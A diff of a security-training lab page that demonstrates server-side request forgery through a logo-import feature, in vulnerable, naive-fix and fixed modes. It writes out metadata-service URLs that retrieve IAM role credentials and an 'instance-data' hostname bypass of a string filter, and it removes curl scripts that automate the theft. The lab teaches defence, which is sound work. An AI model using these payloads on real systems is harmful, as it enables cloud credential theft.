@@ -18,29 +18,39 @@ guide-3-field: logo
 guide-3-submit: default
 guide-4-field: logo
 guide-4-submit: default
-guide-8-field: customer
-guide-9-field: secret
-guide-9-submit: default
-guide-10-field: logo
+guide-5-field: customer
+guide-6-field: secret
+guide-6-submit: default
+guide-7-field: logo
+guide-7-submit: default
+guide-8-field: logo
+guide-8-submit: default
+guide-9-field: customer
+guide-10-field: secret
 guide-10-submit: default
 guide-11-field: logo
 guide-11-submit: default
-guide-15-field: customer
-guide-16-field: secret
-guide-16-submit: default
-guide-17-field: logo
-guide-17-submit: default
-guide-18-field: logo
-guide-18-submit: default
-guide-19-field: logo
-guide-19-submit: default
-guide-20-field: logo
-guide-20-submit: default
+guide-12-field: logo
+guide-12-submit: default
+guide-1-why: Anna Berg, an ordinary customer. Her username.
+guide-2-why: Her password. She lands on Company logo: paste an image address and the worker downloads it. When it is not an image, the page shows what came back.
+guide-3-why: The metadata service's role list. "That link is not an image (text/plain, 20 bytes)", and the text is the role's name: nordvik-fetch-worker. The trace: fetch worker → 169.254.169.254:80 (imds).
+guide-4-why: The address that ends in that role name: the whole credentials JSON, access key, secret key and session token, in the not-an-image box.
+guide-5-why: Naive refuses links that contain 169.254.169.254. Each mode has its own sign-in.
+guide-6-why: Her password.
+guide-7-why: The credentials by address: "That address is not allowed." The plain link fails now.
+guide-8-why: The same path on the service's second name, instance-data, which resolves to the same address. The string check never sees 169.254.169.254: the credentials are back.
+guide-9-why: Fixed imports logos only from the two sites customers use, by exact host name. The same sign-in.
+guide-10-why: Her password.
+guide-11-why: The second name too: "We import logos from www.fjallgear.example and www.ledgerly.example." The trace: instance-data is not an allowed host. The metadata service sees no request.
+guide-12-why: A real logo from Ledgerly: "Logo saved." It is saved only because its bytes and its content type both say PNG.
 cheatsheet: https://cheatsheetseries.owasp.org/cheatsheets/Server_Side_Request_Forgery_Prevention_Cheat_Sheet.html
 source: fetcher/src/variants/ssrf-cloud-metadata
 ---
 
 ## What
+
+![The A10 network: the logo address goes to the portal, the portal hands it to the fetch worker, and the worker asks the metadata service at 169.254.169.254 on the imds network](/img/diagrams/a10-ssrf-cloud-metadata.svg)
 
 Customers can put their company logo on their invoices. On the portal's Company logo page they paste
 the address of an image, the portal hands it to Nordvik's fetch worker, and the worker downloads it.
@@ -49,11 +59,11 @@ If the address is not an image, the page says so, and, to be helpful, **shows wh
 
 The worker runs in the cloud, on an instance with a role, so that it can use the cloud's services.
 Every cloud answers the instance's questions at one fixed link-local address, `169.254.169.254`: the
-**instance metadata service**. Ask it for the instance's role and it names it; ask for the role's
-credentials and it hands over a temporary access key, secret key and session token. It needs no
-password, because only the instance itself can reach it. Or so the design says: the worker fetches
-whatever address a customer types, so a customer can make it ask. The famous cloud breaches that
-began with SSRF all read this address.
+**instance metadata service**. EC2's DNS also answers the name `instance-data` with that address. Ask
+the service for the instance's role and it names it; ask for the role's credentials and it hands over
+a temporary access key, secret key and session token. It needs no password, because only the instance
+itself can reach it. Or so the design says: the worker fetches whatever address a customer types, so a
+customer can make it ask. The famous cloud breaches that began with SSRF all read this address.
 
 ## Demo
 
@@ -69,144 +79,78 @@ and her password:
 midsommar-pole-7
 ```
 
-She lands on Company logo. A logo link works as it should: an image address saves the logo. Now
-give the import the metadata service's address for the role list:
+She lands on Company logo. An image address saves the logo, as it should. Now give the import the
+metadata service's address for the role list:
 
 ```victim
 http://169.254.169.254/latest/meta-data/iam/security-credentials/
 ```
 
 "That link is not an image (text/plain, 20 bytes)", and below it the name of the instance's role,
-`nordvik-fetch-worker`. The role's credentials are at the address that ends in that name:
+`nordvik-fetch-worker`. The trace names the hop: `fetch worker → 169.254.169.254:80 (imds): curl GET
+http://169.254.169.254/latest/meta-data/iam/security-credentials/ → 200 text/plain`. The role's
+credentials are at the address that ends in that name:
 
 ```victim
 http://169.254.169.254/latest/meta-data/iam/security-credentials/nordvik-fetch-worker
 ```
 
-The page now shows the JSON a cloud SDK would use: an access key, `DEMO-ACCESS-KEY-NOT-REAL`, a secret
-key and a session token. With those, an attacker acts as the worker's role from anywhere (here the
-keys are fake, in a real account they are not). The same from the attacker box, signed in as Anna:
-
-```attacker-terminal
-curl -s -c ~/vulnerable.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://portal:3000/v/ssrf-cloud-metadata/vulnerable/login -d customer=anna.berg -d secret=midsommar-pole-7
-```
-
-```attacker-terminal
-curl -s -b ~/vulnerable.jar http://portal:3000/v/ssrf-cloud-metadata/vulnerable/account/logo --data-urlencode logo=http://169.254.169.254/latest/meta-data/iam/security-credentials/ | grep -o 'nordvik-fetch-worker'
-```
-
-```attacker-terminal
-curl -s -b ~/vulnerable.jar http://portal:3000/v/ssrf-cloud-metadata/vulnerable/account/logo --data-urlencode logo=http://169.254.169.254/latest/meta-data/iam/security-credentials/nordvik-fetch-worker | grep -o 'DEMO-ACCESS-KEY-NOT-REAL' | head -1
-```
-
-The role name and then the access key print. The trace strip shows the worker's `curl GET` of the
-metadata address.
+The box now shows the whole JSON a cloud SDK would use: an access key, `DEMO-ACCESS-KEY-NOT-REAL`, a
+secret key, a session token and when they expire. With those, an attacker acts as the worker's role from
+anywhere (here the keys are fake, in a real account they are not).
 
 **2. Naive fix.** Switch to *Naive fix* (press `2`) and sign in as Anna again: each mode has its own
-sign-in. Her username:
+sign-in.
 
 ```victim
 anna.berg
 ```
 
-and her password:
-
 ```victim
 midsommar-pole-7
 ```
 
-The developer refuses the metadata address.
-Paste the credentials address again:
+The developer refuses the metadata address. The credentials address again:
 
 ```victim
 http://169.254.169.254/latest/meta-data/iam/security-credentials/nordvik-fetch-worker
 ```
 
-"That address is not allowed." The check looks for the address as text. The metadata service has a
-second name, `instance-data`, which resolves to the same address (as it does on EC2):
+"That address is not allowed." The check looks for the address as text. The service's second name,
+`instance-data`, resolves to the same address:
 
 ```victim
 http://instance-data/latest/meta-data/iam/security-credentials/nordvik-fetch-worker
 ```
 
 The credentials are back, access key and all. The trace says why: `naive filter: the link does not
-contain 169.254.169.254 → allowed`. From the attacker box:
+contain 169.254.169.254 → allowed`.
 
-```attacker-terminal
-curl -s -c ~/naive.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://portal:3000/v/ssrf-cloud-metadata/naive/login -d customer=anna.berg -d secret=midsommar-pole-7
-```
-
-```attacker-terminal
-curl -s -b ~/naive.jar http://portal:3000/v/ssrf-cloud-metadata/naive/account/logo --data-urlencode logo=http://169.254.169.254/latest/meta-data/iam/security-credentials/nordvik-fetch-worker | grep -o 'That address is not allowed.'
-```
-
-```attacker-terminal
-curl -s -b ~/naive.jar http://portal:3000/v/ssrf-cloud-metadata/naive/account/logo --data-urlencode logo=http://instance-data/latest/meta-data/iam/security-credentials/nordvik-fetch-worker | grep -o 'DEMO-ACCESS-KEY-NOT-REAL' | head -1
-```
-
-**3. Fixed.** Switch to *Fixed* (press `3`) and sign in as Anna again: each mode has its own
-sign-in. Her username:
+**3. Fixed.** Switch to *Fixed* (press `3`) and sign in as Anna again.
 
 ```victim
 anna.berg
 ```
 
-and her password:
-
 ```victim
 midsommar-pole-7
 ```
 
-Every metadata address gets the same answer: the role
-list, the credentials, and the second name:
-
-```victim
-http://169.254.169.254/latest/meta-data/iam/security-credentials/
-```
-
-```victim
-http://169.254.169.254/latest/meta-data/iam/security-credentials/nordvik-fetch-worker
-```
+The second name, the one that got past Naive:
 
 ```victim
 http://instance-data/latest/meta-data/iam/security-credentials/nordvik-fetch-worker
 ```
 
-"We import logos from www.fjallgear.example and www.ledgerly.example." The trace says `fixed:
-instance-data is not an allowed host → refused`, and the metadata service never sees a request. A
-logo from a site customers do import from still works:
+"We import logos from www.fjallgear.example and www.ledgerly.example." The address and the role list get
+the same answer. The trace says `fixed: instance-data is not an allowed host → refused`, and the metadata
+service never sees a request. A logo from a site customers do import from still works:
 
 ```victim
 http://www.ledgerly.example/logo.png
 ```
 
-"Logo saved", and the page shows it. From the attacker box:
-
-```attacker-terminal
-curl -s -c ~/fixed.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://portal:3000/v/ssrf-cloud-metadata/fixed/login -d customer=anna.berg -d secret=midsommar-pole-7
-```
-
-```attacker-terminal
-curl -s -b ~/fixed.jar http://portal:3000/v/ssrf-cloud-metadata/fixed/account/logo --data-urlencode logo=http://169.254.169.254/latest/meta-data/iam/security-credentials/ | grep -o 'We import logos from www.fjallgear.example and www.ledgerly.example.'
-```
-
-```attacker-terminal
-curl -s -b ~/fixed.jar http://portal:3000/v/ssrf-cloud-metadata/fixed/account/logo --data-urlencode logo=http://169.254.169.254/latest/meta-data/iam/security-credentials/nordvik-fetch-worker | grep -o 'We import logos from www.fjallgear.example and www.ledgerly.example.'
-```
-
-```attacker-terminal
-curl -s -b ~/fixed.jar http://portal:3000/v/ssrf-cloud-metadata/fixed/account/logo --data-urlencode logo=http://instance-data/latest/meta-data/iam/security-credentials/nordvik-fetch-worker | grep -o 'We import logos from www.fjallgear.example and www.ledgerly.example.'
-```
-
-```attacker-terminal
-curl -s -b ~/fixed.jar http://portal:3000/v/ssrf-cloud-metadata/fixed/account/logo --data-urlencode logo=http://www.ledgerly.example/logo.png | grep -o 'Logo saved.'
-```
-
-```attacker-terminal
-curl -s -b ~/fixed.jar -o /dev/null -w '%{content_type}\n' http://portal:3000/v/ssrf-cloud-metadata/fixed/account/logo/image
-```
-
-The logo is served back as `image/png`.
+"Logo saved", and the page shows it.
 
 ## Why
 
